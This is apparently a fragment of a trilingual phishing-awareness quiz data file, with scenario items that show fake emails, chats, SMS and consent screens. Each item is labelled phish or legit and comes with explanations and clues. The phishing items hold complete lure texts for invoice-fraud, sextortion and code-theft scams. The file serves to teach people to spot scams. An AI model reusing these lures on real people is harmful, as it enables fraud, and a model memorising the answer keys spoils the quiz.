+ "indices":[{"ar":"«تحقق» يطلب Win+R ثم Ctrl+V ثم Enter.","en":"A “check” that asks for Win+R, then Ctrl+V, then Enter.","fr":"Une « vérification » qui demande Win+R, puis Ctrl+V, puis Entrée."},{"ar":"الصفحة نسخت في الحافظة أمرًا لم تكتبه.","en":"The page copied a command you never typed.","fr":"La page a copié une commande que vous n'avez pas tapée."},{"ar":"القفل 🔒 يعني أن الاتصال مشفّر فقط، لا أن الموقع آمن.","en":"The 🔒 only means the connection is encrypted, not that the site is safe.","fr":"Le 🔒 signifie seulement que la connexion est chiffrée, pas que le site est sûr."}]},
+{"id":"p13","type":"email","difficulty":3,"answer":"phish",
+ "context":{"ar":"تعمل في المشتريات، وتدفع لـ«الأطلس للتوريد» كل شهر منذ سنتين. عنوان المرسل هو نفسه المعتاد.","en":"You work in purchasing and have paid Atlas Supply every month for two years. The sender address is the usual one.","fr":"Vous travaillez aux achats et payez Atlas Fournitures chaque mois depuis deux ans. L'adresse de l'expéditeur est celle d'habitude."},
+ "scene":{"kind":"email","fromName":{"ar":"الأطلس للتوريد – المحاسبة","en":"Atlas Supply – Accounts","fr":"Atlas Fournitures – Comptabilité"},"fromAddr":"comptabilite@atlas-supply.mr","time":"11:26","attach":"RIB_nouveau.pdf","attachSize":"88 KB",
+  "subject":{"ar":"Re: الفاتورة 2026-114 – تحديث بيانات الدفع","en":"Re: Invoice 2026-114 – updated payment details","fr":"Re : Facture 2026-114 – mise à jour des coordonnées bancaires"},
+  "body":{"ar":"السلام عليكم،\nبسبب تدقيق داخلي غيّرنا حسابنا البنكي. يرجى تحويل مبلغ الفاتورة 2026-114 (480000 MRU) إلى الحساب الجديد:\nMR13 0004 4000 1234 5678 9012 345\nهاتف المكتب معطّل هذه الأيام، فالرجاء الرد على هذا البريد فقط لتأكيد التحويل.","en":"Hello,\nFollowing an internal audit we have changed our bank account. Please transfer the amount of invoice 2026-114 (480000 MRU) to the new account:\nMR13 0004 4000 1234 5678 9012 345\nOur office phone is out of order these days, so please only reply to this email to confirm the transfer.","fr":"Bonjour,\nSuite à un audit interne, nous avons changé de compte bancaire. Merci de virer le montant de la facture 2026-114 (480000 MRU) sur le nouveau compte :\nMR13 0004 4000 1234 5678 9012 345\nLe téléphone du bureau est en panne ces jours-ci, merci de répondre uniquement à cet e-mail pour confirmer le virement."},
+  "inspect":[{"k":{"ar":"عنوان الرد (Reply-To)","en":"Reply-To address","fr":"Adresse de réponse (Reply-To)"},"v":"atlas.compta@mailbox-secure.top"},
+   {"k":{"ar":"سجل المراسلات","en":"Conversation history","fr":"Historique des échanges"},"v":{"ar":"البريد جاء ردًّا داخل محادثة حقيقية سابقة: حساب المورّد مخترق على الأرجح.","en":"The email arrived as a reply in a real earlier thread: the supplier's mailbox is probably hacked.","fr":"L'e-mail arrive en réponse dans un vrai fil existant : la messagerie du fournisseur est probablement piratée."}}]},
+ "explanation":{"ar":"هذا احتيال البريد المهني (BEC): المحتال اخترق بريد المورّد أو قلّده، ثم يطلب تغيير الحساب البنكي، وردّك يذهب إلى عنوان آخر يملكه هو. القاعدة: أي تغيير لحساب بنكي يُتحقق منه بالهاتف على رقم معروف مسبقًا، وليس من البريد نفسه.","en":"This is Business Email Compromise (BEC): the scammer hacked or imitated the supplier's mailbox and asks you to change the bank account, while your reply goes to another address they own. The rule: any bank account change is verified by phone on a number you already know, never through the email itself.","fr":"C'est une fraude au président / BEC : l'escroc a piraté ou imité la messagerie du fournisseur et demande de changer le compte bancaire, tandis que votre réponse part vers une autre adresse qu'il contrôle. La règle : tout changement de RIB se vérifie par téléphone, sur un numéro déjà connu, jamais via l'e-mail lui-même."},
+ "indices":[{"ar":"تغيير مفاجئ للحساب البنكي.","en":"A sudden change of bank account.","fr":"Un changement soudain de compte bancaire."},{"ar":"عنوان الرد يختلف عن عنوان المرسل.","en":"The reply address differs from the sender address.","fr":"L'adresse de réponse diffère de celle de l'expéditeur."},{"ar":"«الهاتف معطّل، رُدّ على البريد فقط» لمنعك من التحقق.","en":"“Phone out of order, only reply by email” to stop you checking.","fr":"« Téléphone en panne, répondez par e-mail » pour vous empêcher de vérifier."}]},
+{"id":"p14","type":"email","difficulty":1,"answer":"phish",
+ "context":{"ar":"أنت مشترك في NourTel وتدفع فواتيرك عبر تطبيقها.","en":"You're a NourTel customer and pay your bills through their app.","fr":"Vous êtes client NourTel et payez vos factures dans l'application."},
+ "scene":{"kind":"email","fromName":{"ar":"NourTel – الفوترة","en":"NourTel – Billing","fr":"NourTel – Facturation"},"time":"18:40","attach":"Facture.pdf","attachSize":"212 KB",
+  "subject":{"ar":"فاتورتك غير المدفوعة – إشعار أخير قبل قطع الخط","en":"Your unpaid bill – final notice before suspension","fr":"Votre facture impayée – dernier avis avant suspension"},
+  "body":{"ar":"عميلنا الكريم،\nلم نستلم دفع فاتورتك الأخيرة. افتح الفاتورة المرفقة وادفع خلال 48 ساعة لتجنّب قطع الخط.","en":"Dear customer,\nWe have not received payment for your latest bill. Open the attached invoice and pay within 48 hours to avoid suspension of your line.","fr":"Cher client,\nNous n'avons pas reçu le paiement de votre dernière facture. Ouvrez la facture jointe et payez sous 48 heures pour éviter la suspension de votre ligne."},
+  "inspect":[{"k":{"ar":"الاسم الكامل للملف","en":"Full file name","fr":"Nom complet du fichier"},"v":"Facture.pdf.exe"},
+   {"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":"facturation@nourtel-billing.click"}]},
+ "explanation":{"ar":"يخفي Windows امتدادات الملفات المعروفة، فيظهر Facture.pdf.exe على أنه Facture.pdf. لكنه برنامج تنفيذي، وفتحه يثبّت برمجية خبيثة. والمرسل ليس نطاق NourTel. تحقق من فاتورتك في التطبيق الرسمي.","en":"Windows hides known file extensions, so Facture.pdf.exe shows up as Facture.pdf. But it's a program, and opening it installs malware. And the sender isn't a NourTel domain. Check your bill in the official app.","fr":"Windows masque les extensions connues : Facture.pdf.exe s'affiche comme Facture.pdf. Mais c'est un programme, et l'ouvrir installe un logiciel malveillant. Et l'expéditeur n'est pas un domaine NourTel. Vérifiez votre facture dans l'application officielle."},
+ "indices":[{"ar":"المرفق برنامج .exe متنكر في PDF.","en":"The attachment is an .exe disguised as a PDF.","fr":"La pièce jointe est un .exe déguisé en PDF."},{"ar":"نطاق المرسل nourtel-billing.click.","en":"The sender's domain is nourtel-billing.click.","fr":"Le domaine de l'expéditeur est nourtel-billing.click."},{"ar":"تهديد بقطع الخط خلال 48 ساعة.","en":"A threat to cut your line within 48 hours.","fr":"Menace de coupure sous 48 heures."}]},
+{"id":"p15","type":"chat","difficulty":2,"answer":"phish",
+ "context":{"ar":"قبل يومين راسلتك «لينا» بعرض عمل: تضع إعجابًا على فيديوهات وتربح مالًا. ودفعت لك فعلًا 900 MRU.","en":"Two days ago “Lina” offered you a job: like videos and earn money. She really did pay you 900 MRU.","fr":"Il y a deux jours, « Lina » vous a proposé un travail : liker des vidéos contre de l'argent. Elle vous a vraiment payé 900 MRU."},
+ "scene":{"kind":"chat","contact":{"ar":"لينا – توظيف عن بعد","en":"Lina – Remote jobs","fr":"Lina – Emploi à distance"},"sub":"+44 7911 204583",
+  "msgs":[{"t":{"ar":"مبروك! 🎉 أكملت مهام اليوم وربحت 900 MRU، وقد حوّلناها لك.","en":"Congrats! 🎉 You finished today's tasks and earned 900 MRU, already sent to you.","fr":"Bravo ! 🎉 Vous avez fini les tâches du jour et gagné 900 MRU, déjà envoyés."},"time":"18:02"},
+   {"me":true,"t":{"ar":"وصلتني، شكرًا!","en":"Got it, thanks!","fr":"Bien reçu, merci !"},"time":"18:02"},
+   {"t":{"ar":"الآن انتقل إلى مستوى VIP: مهام بـ 5000 MRU للواحدة 💰 فقط أودِع 10000 MRU لتفعيل حسابك على tasks-vip.top، وستسترجعها مع أرباحك.","en":"Now move up to VIP level: tasks paying 5000 MRU each 💰 Just deposit 10000 MRU to activate your account on tasks-vip.top, and you'll get it back with your earnings.","fr":"Passez maintenant au niveau VIP : des tâches à 5000 MRU chacune 💰 Déposez seulement 10000 MRU pour activer votre compte sur tasks-vip.top, vous les récupérerez avec vos gains."},"time":"18:03"}],
+  "inspect":[{"k":{"ar":"حساب المرسلة","en":"The sender's account","fr":"Le compte de l'expéditrice"},"v":{"ar":"رقم أجنبي، وصورة الملف مأخوذة من بنك صور على الإنترنت.","en":"A foreign number, and the profile photo comes from a stock photo site.","fr":"Un numéro étranger, et la photo de profil vient d'une banque d'images."}},
+   {"k":{"ar":"موقع المهام","en":"The task site","fr":"Le site des tâches"},"v":"tasks-vip.top"}]},
+ "explanation":{"ar":"احتيال «المهام»: يدفعون لك مبالغ صغيرة لكسب ثقتك، ثم يطلبون «إيداعًا» لفتح مستوى أعلى. بعد الإيداع تظهر أرباح وهمية على الموقع، ويُطلب منك إيداع المزيد لسحبها، ولن تسحب شيئًا أبدًا. العمل الحقيقي لا يطلب منك أن تدفع لتعمل.","en":"The “task” scam: they pay you small amounts to win your trust, then ask for a “deposit” to unlock a higher level. After that, fake earnings appear on the site and you're asked to deposit more to withdraw them, and you never withdraw anything. A real job never asks you to pay to work.","fr":"L'arnaque aux « tâches » : on vous verse de petites sommes pour gagner votre confiance, puis on exige un « dépôt » pour débloquer un niveau supérieur. Ensuite, de faux gains s'affichent et on vous demande de déposer encore pour les retirer, sans jamais rien récupérer. Un vrai travail ne demande jamais de payer pour travailler."},
+ "indices":[{"ar":"عمل يطلب منك أن تدفع أولًا.","en":"A job that asks you to pay first.","fr":"Un travail qui demande de payer d'abord."},{"ar":"أرباح سهلة وغير واقعية مقابل إعجابات.","en":"Easy, unrealistic earnings for likes.","fr":"Des gains faciles et irréalistes pour des likes."},{"ar":"دفعة صغيرة حقيقية في البداية لكسب الثقة.","en":"A small real payment at first to build trust.","fr":"Un petit vrai paiement au début pour gagner la confiance."}]},
+{"id":"p16","type":"chat","difficulty":2,"answer":"phish",
+ "context":{"ar":"عائشة زميلتك في الجامعة. وصلك فعلًا رمز تحقق قبل لحظات.","en":"Aïcha is a university classmate. A verification code really did just arrive on your phone.","fr":"Aïcha est une camarade de fac. Un code de vérification vient vraiment d'arriver sur votre téléphone."},
+ "scene":{"kind":"chat","contact":{"ar":"عائشة 🌸","en":"Aïcha 🌸","fr":"Aïcha 🌸"},"sub":{"ar":"متصلة الآن","en":"online","fr":"en ligne"},
+  "banner":{"app":"SMS · Dardasha","t":{"ar":"رمز التحقق الخاص بك في Dardasha هو 482-917. لا تشاركه مع أي أحد.","en":"Your Dardasha verification code is 482-917. Don't share it with anyone.","fr":"Votre code de vérification Dardasha est 482-917. Ne le partagez avec personne."}},
+  "msgs":[{"t":{"ar":"سلام! 🙈 أرسلتُ لك رمزًا بالخطأ، كنت أفعّل حسابي الجديد وكتبت رقمك بدل رقمي.","en":"Hi! 🙈 I sent you a code by mistake, I was activating my new account and typed your number instead of mine.","fr":"Coucou ! 🙈 Je t'ai envoyé un code par erreur, j'activais mon nouveau compte et j'ai tapé ton numéro au lieu du mien."},"time":"20:15"},
+   {"t":{"ar":"أرسله لي بسرعة من فضلك قبل أن تنتهي صلاحيته 🙏","en":"Please send it to me quickly before it expires 🙏","fr":"Envoie-le-moi vite s'il te plaît avant qu'il expire 🙏"},"time":"20:15"}],
+  "inspect":[{"k":{"ar":"نص الرمز","en":"What the code is for","fr":"À quoi sert le code"},"v":{"ar":"الرمز لتسجيل الدخول إلى حسابك أنت على Dardasha من جهاز جديد.","en":"The code is for signing in to your own Dardasha account from a new device.","fr":"Le code sert à se connecter à votre propre compte Dardasha depuis un nouvel appareil."}},
+   {"k":{"ar":"حساب عائشة","en":"Aïcha's account","fr":"Le compte d'Aïcha"},"v":{"ar":"مخترق منذ أمس: أرسل الطلب نفسه إلى عدة أصدقاء.","en":"Hacked since yesterday: it sent the same request to several friends.","fr":"Piraté depuis hier : il a envoyé la même demande à plusieurs amis."}}]},
+ "explanation":{"ar":"لا أحد يستطيع أن يرسل إليك «بالخطأ» رمزًا يخصه. الرمز وصل لأن المحتال يحاول الدخول إلى حسابك أنت، وإن أرسلته يسرق حسابك ويكرر الحيلة مع أصدقائك. الرمز لا يُشارك أبدًا، حتى مع صديق.","en":"Nobody can send you their own code “by mistake”. The code arrived because the scammer is trying to sign in to your account, and if you send it they steal your account and repeat the trick on your friends. Never share a code, not even with a friend.","fr":"Personne ne peut vous envoyer « par erreur » son propre code. Le code est arrivé parce que l'escroc tente de se connecter à votre compte ; si vous l'envoyez, il le vole et recommence avec vos amis. Un code ne se partage jamais, même avec un ami."},
+ "indices":[{"ar":"طلب رمز تحقق وصل إلى هاتفك أنت.","en":"A request for a code that arrived on your phone.","fr":"On vous demande un code arrivé sur votre téléphone."},{"ar":"الرسالة نفسها تقول: «لا تشاركه مع أي أحد».","en":"The SMS itself says: “don't share it with anyone”.","fr":"Le SMS lui-même dit : « ne le partagez avec personne »."},{"ar":"استعجال: «قبل أن تنتهي صلاحيته».","en":"Urgency: “before it expires”.","fr":"Urgence : « avant qu'il expire »."}]},
+{"id":"p17","type":"web","difficulty":3,"answer":"phish",
+ "context":{"ar":"وصلك بريد «مستند مشترك معك». ضغطت عليه، فطلب منك الدخول بحساب الجامعة، ثم ظهرت هذه الصفحة.","en":"You got a “document shared with you” email. You clicked, signed in with your university account, and then this page appeared.","fr":"Vous avez reçu un e-mail « document partagé avec vous ». Vous avez cliqué, vous êtes connecté avec votre compte universitaire, puis cette page est apparue."},
+ "scene":{"kind":"web","widget":"oauth","url":"https://login.u-almanara.mr/oauth/consent","account":"student@u-almanara.mr",
+  "title":{"ar":"«PDF Converter Pro» يطلب الإذن بـ:","en":"“PDF Converter Pro” wants to:","fr":"« PDF Converter Pro » souhaite :"},
+  "perms":[{"ar":"قراءة بريدك وتعديله وحذفه","en":"Read, change and delete your email","fr":"Lire, modifier et supprimer vos e-mails"},{"ar":"إرسال رسائل باسمك","en":"Send email as you","fr":"Envoyer des e-mails en votre nom"},{"ar":"الوصول إلى كل ملفاتك","en":"Access all your files","fr":"Accéder à tous vos fichiers"},{"ar":"الاحتفاظ بالوصول حتى حين لا تستعمله","en":"Keep access even when you're not using it","fr":"Garder l'accès même quand vous ne l'utilisez pas"}],
+  "yes":{"ar":"قبول","en":"Accept","fr":"Accepter"},"no":{"ar":"إلغاء","en":"Cancel","fr":"Annuler"},
+  "inspect":[{"k":{"ar":"ناشر التطبيق","en":"App publisher","fr":"Éditeur de l'application"},"v":{"ar":"ناشر غير موثّق: dev-tools-7781، ولا علاقة له بالجامعة.","en":"Unverified publisher: dev-tools-7781, unrelated to the university.","fr":"Éditeur non vérifié : dev-tools-7781, sans lien avec l'université."}},
+   {"k":{"ar":"الأذونات التقنية","en":"Technical permissions","fr":"Autorisations techniques"},"v":"Mail.ReadWrite · Mail.Send · Files.Read.All · offline_access"}]},
+ "explanation":{"ar":"الصفحة حقيقية فعلًا (login.u-almanara.mr)، وهذا ما يجعل الحيلة خبيثة: المحتال لا يسرق كلمة سرك، بل يطلب أن تمنح تطبيقه إذنًا دائمًا لقراءة بريدك وإرساله وحذفه. محوّل PDF لا يحتاج بريدك. اضغط «إلغاء» وأبلغ قسم تقنية المعلومات.","en":"The page really is genuine (login.u-almanara.mr), and that's what makes this trick nasty: the scammer doesn't steal your password, they ask you to give their app permanent permission to read, send and delete your email. A PDF converter doesn't need your email. Tap “Cancel” and tell the IT department.","fr":"La page est vraiment authentique (login.u-almanara.mr), et c'est ce qui rend la ruse vicieuse : l'escroc ne vole pas votre mot de passe, il vous demande d'accorder à son application un accès permanent pour lire, envoyer et supprimer vos e-mails. Un convertisseur PDF n'a pas besoin de vos e-mails. Touchez « Annuler » et prévenez le service informatique."},
+ "indices":[{"ar":"تطبيق مجهول من ناشر غير موثّق.","en":"An unknown app from an unverified publisher.","fr":"Une application inconnue d'un éditeur non vérifié."},{"ar":"أذونات أكبر بكثير مما يحتاجه «محوّل PDF».","en":"Far more permissions than a “PDF converter” needs.","fr":"Bien plus d'autorisations qu'un « convertisseur PDF » n'en a besoin."},{"ar":"وصل عبر بريد «مستند مشترك» لم تكن تنتظره.","en":"It came from a “shared document” email you weren't expecting.","fr":"Arrivé via un e-mail « document partagé » inattendu."}]},
+{"id":"p18","type":"email","difficulty":2,"answer":"phish",
+ "context":{"ar":"استعملت فعلًا كلمة السر Nour2019 قبل سنوات في موقع ألعاب، ثم غيّرتها.","en":"You really did use the password Nour2019 years ago on a gaming site, then changed it.","fr":"Vous avez vraiment utilisé le mot de passe Nour2019 il y a des années sur un site de jeux, puis vous l'avez changé."},
+ "scene":{"kind":"email","fromName":"Anonymous","fromAddr":"x9k2v@mailbox-secure.top","time":"03:12",
+  "subject":{"ar":"كلمة سرك هي Nour2019","en":"Your password is Nour2019","fr":"Votre mot de passe est Nour2019"},
+  "body":{"ar":"أعرف كلمة سرك: Nour2019\nاخترقت جهازك منذ أشهر وسجّلت كاميرتك وأنت تتصفح. ادفع ما يعادل 500 دولار بالعملات الرقمية خلال 48 ساعة، وإلا أرسلت الفيديو إلى كل جهات اتصالك.","en":"I know your password: Nour2019\nI hacked your device months ago and recorded your camera while you browsed. Pay the equivalent of 500 dollars in cryptocurrency within 48 hours, or I'll send the video to all your contacts.","fr":"Je connais votre mot de passe : Nour2019\nJ'ai piraté votre appareil il y a des mois et filmé votre caméra pendant que vous naviguiez. Payez l'équivalent de 500 dollars en cryptomonnaie sous 48 heures, sinon j'envoie la vidéo à tous vos contacts."},
+  "inspect":[{"k":{"ar":"مصدر كلمة السر","en":"Where the password comes from","fr":"Origine du mot de passe"},"v":{"ar":"موجودة في تسريب بيانات قديم لموقع ألعاب (2019) منشور على الإنترنت.","en":"It appears in an old data leak from a gaming site (2019) published online.","fr":"Il figure dans une ancienne fuite de données d'un site de jeux (2019) publiée en ligne."}},
+   {"k":{"ar":"المستلمون","en":"Recipients","fr":"Destinataires"},"v":{"ar":"الرسالة نفسها أُرسلت إلى آلاف العناوين، مع كلمات سر مختلفة.","en":"The same message went to thousands of addresses, each with a different password.","fr":"Le même message a été envoyé à des milliers d'adresses, chacune avec un mot de passe différent."}}]},
+ "explanation":{"ar":"ابتزاز جماعي: المحتال حصل على قائمة كلمات سر مسرّبة قديمة ويرسل التهديد نفسه للجميع. لا فيديو ولا اختراق، بل كلمة سر قديمة فقط. لا تدفع ولا ترد، وغيّر كلمة السر في كل موقع استعملتها فيه، وفعّل التحقق الثنائي.","en":"Mass blackmail: the scammer got an old list of leaked passwords and sends the same threat to everyone. No video, no hacking, just an old password. Don't pay or reply; change that password wherever you used it and turn on two-factor authentication.","fr":"Chantage de masse : l'escroc a obtenu une vieille liste de mots de passe divulgués et envoie la même menace à tout le monde. Pas de vidéo ni de piratage, juste un ancien mot de passe. Ne payez pas, ne répondez pas ; changez ce mot de passe partout où vous l'avez utilisé et activez la double authentification."},
+ "indices":[{"ar":"كلمة سر قديمة من تسريب، وليست دليلًا على اختراق.","en":"An old leaked password is not proof of hacking.","fr":"Un vieux mot de passe divulgué n'est pas une preuve de piratage."},{"ar":"تهديد ومهلة 48 ساعة ودفع بالعملات الرقمية.","en":"Threats, a 48-hour deadline and crypto payment.","fr":"Menaces, délai de 48 heures et paiement en crypto."},{"ar":"لا دليل: لا صورة ولا أي تفاصيل عن جهازك.","en":"No proof: no picture, no detail about your device.","fr":"Aucune preuve : ni image, ni détail sur votre appareil."}]},
+{"id":"r01","type":"sms","difficulty":1,"answer":"legit",
+ "context":{"ar":"قبل ثوانٍ فتحت تطبيق بنك الواحة على هاتفك وضغطت «إرسال الرمز».","en":"A few seconds ago you opened the Oasis Bank app on your phone and tapped “Send code”.","fr":"Il y a quelques secondes, vous avez ouvert l'application Banque Oasis et touché « Envoyer le code »."},
+ "scene":{"kind":"sms","sender":"OasisBank","time":"16:20","msgs":[{"t":{"ar":"رمز الدخول إلى تطبيق بنك الواحة: 739204. صالح 5 دقائق. لن نطلب منك هذا الرمز أبدًا بالهاتف أو الرسائل.","en":"Your Oasis Bank app sign-in code: 739204. Valid for 5 minutes. We will never ask you for this code by phone or message.","fr":"Code de connexion à l'application Banque Oasis : 739204. Valable 5 minutes. Nous ne vous demanderons jamais ce code par téléphone ou message."}}],
+  "inspect":[{"k":{"ar":"المرسل","en":"Sender","fr":"Expéditeur"},"v":{"ar":"OasisBank — المعرّف نفسه في رسائل البنك السابقة في المحادثة نفسها.","en":"OasisBank — the same sender ID as the bank's earlier messages in this thread.","fr":"OasisBank — le même identifiant que les précédents messages de la banque dans ce fil."}},
+   {"k":{"ar":"الروابط","en":"Links","fr":"Liens"},"v":{"ar":"لا يوجد أي رابط ولا أي طلب.","en":"No link and no request at all.","fr":"Aucun lien et aucune demande."}}]},
+ "explanation":{"ar":"أنت من طلب الرمز للتو، والرسالة لا تحتوي رابطًا، بل تحذّرك من مشاركته. استعمله في التطبيق فقط، ولا تعطه لأي شخص يتصل بك.","en":"You requested the code just now, and the message has no link; it even warns you not to share it. Use it in the app only, and never give it to anyone who calls you.","fr":"Vous venez de demander ce code, et le message ne contient aucun lien ; il vous met même en garde. Utilisez-le seulement dans l'application, et ne le donnez à personne qui vous appelle."},
+ "indices":[{"ar":"أنت طلبت الرمز قبل ثوانٍ.","en":"You asked for the code seconds ago.","fr":"Vous avez demandé le code il y a quelques secondes."},{"ar":"لا رابط ولا طلب للرد.","en":"No link, no request to reply.","fr":"Pas de lien, pas de demande de réponse."},{"ar":"تحذير صريح: لا تشارك الرمز.","en":"A clear warning: don't share the code.","fr":"Un avertissement clair : ne partagez pas le code."}]},
+{"id":"r02","type":"email","difficulty":2,"answer":"legit",
+ "context":{"ar":"لديك حساب في بنك الواحة (oasisbank.mr)، ويصلك كشف حساب في بداية كل شهر.","en":"You have an account at Oasis Bank (oasisbank.mr) and get a statement at the start of each month.","fr":"Vous avez un compte à la Banque Oasis (oasisbank.mr) et recevez un relevé au début de chaque mois."},
+ "scene":{"kind":"email","fromName":{"ar":"بنك الواحة","en":"Oasis Bank","fr":"Banque Oasis"},"fromAddr":"notifications@oasisbank.mr","time":"08:00",
+  "subject":{"ar":"كشف حسابك لشهر نوفمبر متوفر","en":"Your November statement is available","fr":"Votre relevé de novembre est disponible"},
+  "body":{"ar":"مرحبًا،\nكشف حسابك لشهر نوفمبر متاح الآن في تطبيق بنك الواحة، قسم «كشوفاتي».\nلأمانك: لا نرسل روابط ولا مرفقات في رسائلنا، ولن نطلب منك أبدًا كلمة السر أو رمز التحقق.","en":"Hello,\nYour November statement is now available in the Oasis Bank app, under “My statements”.\nFor your safety: we never put links or attachments in our emails, and we will never ask for your password or verification code.","fr":"Bonjour,\nVotre relevé de novembre est disponible dans l'application Banque Oasis, rubrique « Mes relevés ».\nPour votre sécurité : nous n'envoyons ni liens ni pièces jointes, et ne vous demanderons jamais votre mot de passe ou code de vérification."},
+  "inspect":[{"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":{"ar":"notifications@oasisbank.mr — النطاق الصحيح حرفًا بحرف، والتوقيع الرقمي (DKIM) سليم.","en":"notifications@oasisbank.mr — the exact correct domain, with a valid digital signature (DKIM).","fr":"notifications@oasisbank.mr — le bon domaine, lettre pour lettre, avec une signature numérique (DKIM) valide."}},
+   {"k":{"ar":"الروابط","en":"Links","fr":"Liens"},"v":{"ar":"لا يوجد أي رابط ولا مرفق في الرسالة.","en":"There is no link or attachment in the message.","fr":"Il n'y a aucun lien ni pièce jointe dans le message."}}]},
+ "explanation":{"ar":"النطاق صحيح حرفًا بحرف، والرسالة لا تحتوي رابطًا ولا مرفقًا ولا تطلب شيئًا: تدعوك لفتح التطبيق بنفسك. هذا بالضبط ما تفعله المؤسسات الجادة.","en":"The domain is exactly right, and the message has no link or attachment and asks for nothing: it invites you to open the app yourself. That's exactly what serious organisations do.","fr":"Le domaine est exact, et le message ne contient ni lien ni pièce jointe et ne demande rien : il vous invite à ouvrir l'application vous-même. C'est exactement ce que font les organisations sérieuses."},
+ "indices":[{"ar":"النطاق oasisbank.mr صحيح تمامًا.","en":"The domain oasisbank.mr is exactly right.","fr":"Le domaine oasisbank.mr est parfaitement exact."},{"ar":"لا رابط ولا مرفق ولا طلب.","en":"No link, no attachment, no request.","fr":"Ni lien, ni pièce jointe, ni demande."},{"ar":"رسالة متوقعة: كشف شهري معتاد.","en":"An expected message: the usual monthly statement.","fr":"Un message attendu : le relevé mensuel habituel."}]},
+{"id":"r03","type":"notif","difficulty":2,"answer":"legit",
+ "context":{"ar":"أنت الآن تسجّل الدخول إلى بريد جامعة المنارة على حاسوبك، والشاشة تعرض الرقم 47.","en":"You're signing in to your Al-Manara University email on your computer right now, and the screen shows the number 47.","fr":"Vous vous connectez en ce moment à votre messagerie Al-Manara sur votre ordinateur, et l'écran affiche le nombre 47."},
+ "scene":{"kind":"lock","time":"10:32","date":{"ar":"الخميس 10 ديسمبر","en":"Thursday 10 December","fr":"Jeudi 10 décembre"},
+  "notes":[{"app":"Almanara Auth","ago":{"ar":"الآن","en":"now","fr":"maintenant"},"title":{"ar":"طلب تسجيل دخول · أدخل الرقم المعروض","en":"Sign-in request · enter the number shown","fr":"Demande de connexion · saisissez le nombre affiché"},"t":{"ar":"اكتب الرقم الظاهر على شاشتك للموافقة. نواكشوط · Chrome على Windows","en":"Type the number shown on your screen to approve. Nouakchott · Chrome on Windows","fr":"Tapez le nombre affiché sur votre écran pour approuver. Nouakchott · Chrome sur Windows"}}],
+  "inspect":[{"k":{"ar":"تفاصيل الطلب","en":"Request details","fr":"Détails de la demande"},"v":{"ar":"المكان: نواكشوط · الجهاز: حاسوبك · الوقت: الآن.","en":"Place: Nouakchott · Device: your computer · Time: now.","fr":"Lieu : Nouakchott · Appareil : votre ordinateur · Heure : maintenant."}},
+   {"k":{"ar":"مطابقة الرقم","en":"Number matching","fr":"Correspondance du nombre"},"v":{"ar":"التطبيق يطلب كتابة الرقم الظاهر على حاسوبك (47)، ولا يستطيع محتال بعيد أن يراه.","en":"The app asks you to type the number on your computer (47), which a remote scammer can't see.","fr":"L'application demande de taper le nombre affiché sur votre ordinateur (47), invisible pour un escroc à distance."}}]},
+ "explanation":{"ar":"أنت من بدأ تسجيل الدخول، والتفاصيل تطابق جهازك ومكانك، والتطبيق يطلب «مطابقة الرقم» المعروض على شاشتك. اكتب 47 ووافق بثقة. الفرق مع الإغراق بالطلبات: هنا أنت من بدأ.","en":"You started the sign-in, the details match your device and location, and the app uses number matching with your screen. Type 47 and approve with confidence. The difference from MFA fatigue: here, you started it.","fr":"C'est vous qui avez lancé la connexion, les détails correspondent à votre appareil et à votre lieu, et l'application utilise la correspondance de nombre avec votre écran. Tapez 47 et approuvez sereinement. La différence avec l'inondation de demandes : ici, c'est vous qui avez commencé."},
+ "indices":[{"ar":"أنت بدأت تسجيل الدخول للتو.","en":"You just started the sign-in yourself.","fr":"Vous venez de lancer la connexion vous-même."},{"ar":"المكان والجهاز يطابقان حاسوبك.","en":"Place and device match your computer.","fr":"Le lieu et l'appareil correspondent à votre ordinateur."},{"ar":"مطابقة رقم يظهر على شاشتك أنت.","en":"Matching a number shown on your own screen.","fr":"Un nombre à faire correspondre, affiché sur votre propre écran."}]},
+{"id":"r04","type":"calendar","difficulty":1,"answer":"legit",
+ "context":{"ar":"رأيت أمس على لوحة إعلانات القسم: امتحان الشبكات يوم الاثنين 14 ديسمبر، 08:30، القاعة B12.","en":"Yesterday you saw on the department notice board: Networks exam on Monday 14 December, 08:30, room B12.","fr":"Hier, sur le panneau du département : examen de Réseaux lundi 14 décembre, 08:30, salle B12."},
+ "scene":{"kind":"calendar","month":{"ar":"ديسمبر","en":"DEC","fr":"DÉC."},"day":"14","org":"scolarite@u-almanara.mr",
+  "title":{"ar":"امتحان الشبكات – S5","en":"Networks exam – S5","fr":"Examen de Réseaux – S5"},
+  "when":{"ar":"الاثنين 14 ديسمبر · 08:30 – 10:30","en":"Monday 14 December · 08:30 – 10:30","fr":"Lundi 14 décembre · 08:30 – 10:30"},
+  "place":{"ar":"القاعة B12 – كلية العلوم","en":"Room B12 – Faculty of Science","fr":"Salle B12 – Faculté des sciences"},
+  "note":{"ar":"أحضِر بطاقة الطالب. لا حاجة لأي تسجيل.","en":"Bring your student card. No registration needed.","fr":"Apportez votre carte d'étudiant. Aucune inscription nécessaire."},
+  "yes":{"ar":"قبول","en":"Accept","fr":"Accepter"},"no":{"ar":"ربما","en":"Maybe","fr":"Peut-être"},
+  "inspect":[{"k":{"ar":"المنظّم","en":"Organizer","fr":"Organisateur"},"v":"scolarite@u-almanara.mr"},
+   {"k":{"ar":"المرفقات والروابط","en":"Attachments and links","fr":"Pièces jointes et liens"},"v":{"ar":"لا مرفق ولا رابط.","en":"No attachment, no link.","fr":"Ni pièce jointe ni lien."}}]},
+ "explanation":{"ar":"الدعوة تطابق ما رأيته بعينك على لوحة القسم (اليوم والساعة والقاعة)، وتأتي من نطاق الجامعة الرسمي، ولا تطلب شيئًا. المقارنة بمصدر مستقل هي أفضل طريقة للتحقق.","en":"The invitation matches what you saw with your own eyes on the board (day, time, room), comes from the university's official domain and asks for nothing. Comparing with an independent source is the best check.","fr":"L'invitation correspond à ce que vous avez vu de vos yeux sur le panneau (jour, heure, salle), vient du domaine officiel de l'université et ne demande rien. Comparer avec une source indépendante est la meilleure vérification."},
+ "indices":[{"ar":"يطابق لوحة القسم تمامًا.","en":"It matches the department board exactly.","fr":"Correspond exactement au panneau du département."},{"ar":"من نطاق الجامعة u-almanara.mr.","en":"From the university domain u-almanara.mr.","fr":"Vient du domaine u-almanara.mr."},{"ar":"لا رابط ولا طلب بيانات.","en":"No link and no request for data.","fr":"Ni lien, ni demande de données."}]},
+{"id":"r05","type":"qr","difficulty":1,"answer":"legit",
